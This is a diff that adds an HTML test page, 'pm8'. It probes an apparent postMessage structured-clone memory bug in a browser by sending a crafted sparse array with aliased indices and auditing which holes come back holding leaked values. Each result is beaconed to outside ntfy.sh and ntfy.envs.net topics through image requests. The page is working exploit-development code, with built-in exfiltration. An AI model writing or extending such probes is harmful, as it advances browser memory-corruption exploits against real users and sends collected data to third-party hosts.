@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>pm8</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:14px/1.45 monospace;padding:8px}
+  #big{font:20px/1.35 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #aux{color:#9a85b8;font-size:11px;white-space:pre-wrap;margin-top:10px}
+</style>
+</head>
+<body>
+<div id="big">pm8 starting…</div>
+<div id="aux"></div>
+<script>
+// postMessage on 14.04 does not preserve the duplicate reference (dup=false on
+// every run). The question now is WHERE it points and whether the array is
+// otherwise intact: root has holes except 0, 1, 2 and 65535, so any other
+// populated slot came from memory rather than from the graph.
+//
+// Also tags filler[(65533-1) & 0x7fff] = {t:32764}, the index history aliased,
+// to see whether postMessage uses the same index.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var aux = document.getElementById("aux");
+  var TOPIC = "rmiharl-949beb0e10cc4fa0b3".replace("rmiharl", "rmiharg");
+  var HOSTS = ["ntfy.envs.net", "ntfy.sh"];
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var text = "PM8 " + seq + " " + line;
+    for (var i = 0; i < HOSTS.length; i++) {
+      try {
+        var img = new Image();
+        img.src = "https://" + HOSTS[i] + "/" + TOPIC + "/publish?message=" + encodeURIComponent(text);
+      } catch (e) {}
+    }
+    try { console.log("[PM8] " + text); } catch (e) {}
+    aux.textContent += text + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var FILLER = 0xfffd, CI = 0xffff;
+  var TAG_AT = (FILLER - 1) & 0x7fff;   // 32764, the index history used
+
+  var ref = { kind: "ref" };
+  var filler = new Array(FILLER);
+  filler[0] = 1n << 40n;
+  for (var i = 1; i < FILLER; i++) filler[i] = {};
+  filler[TAG_AT] = { t: TAG_AT };       // only this object has a key
+  var root = new Array(CI + 1);
+  root[0] = filler;
+  root[1] = ref;
+  root[2] = ref;
+  root[CI] = -64000;
+
+  send("START tagAt=" + TAG_AT + " filler=" + FILLER + " ci=" + CI);
+  show("pm8 sent…");
+
+  var done = false;
+  function finish(ev, st) {
+    if (done) return;
+    done = true;
+    var out = "event=" + ev + " isArray=" + (Array.isArray(st)) + " len=" + (st && st.length);
+    var dup = false;
+    try { dup = st[1] === st[2]; } catch (e) {}
+    out += " dup=" + dup;
+
+    var cand = null;
+    try { cand = st[2]; } catch (e) {}
+    out += " slotType=" + (cand === null ? "null" : typeof cand);
+    if (cand && typeof cand === "object") {
+      var keys = -1; try { keys = Object.keys(cand).length; } catch (e) {}
+      out += " keys=" + keys;
+      try { if (cand.t !== undefined) out += " t=" + cand.t + " tagged=" + (cand.t === TAG_AT); } catch (e) {}
+    } else if (typeof cand === "number") {
+      out += " val=" + String(cand).slice(0, 18);
+    }
+    send("RESULT " + out);
+
+    // Hole audit: every index other than 0,1,2,CI should be undefined.
+    var filled = 0, firsts = [];
+    try {
+      for (var k = 0; k < st.length; k++) {
+        if (k === 0 || k === 1 || k === 2 || k === CI) continue;
+        var v = st[k];
+        if (v !== undefined) {
+          filled++;
+          if (firsts.length < 6) {
+            firsts.push(k + ":" + (v === null ? "null" : typeof v) +
+              (typeof v === "number" ? "=" + String(v).slice(0, 14) : ""));
+          }
+        }
+      }
+    } catch (e) { firsts.push("audit-threw:" + e.name); }
+    var audit = "AUDIT filled=" + filled + " first=[" + firsts.join(" ") + "]";
+    send(audit);
+    show(out + "\n" + audit);
+  }
+
+  try {
+    window.addEventListener("message", function (e) { finish("message", e.data); });
+    window.postMessage(root, "*");
+    setTimeout(function () { finish("timeout", null); }, 6000);
+  } catch (e) {
+    finish("throw:" + e.name, null);
+  }
+})();
+</script>
+</body>
+</html>
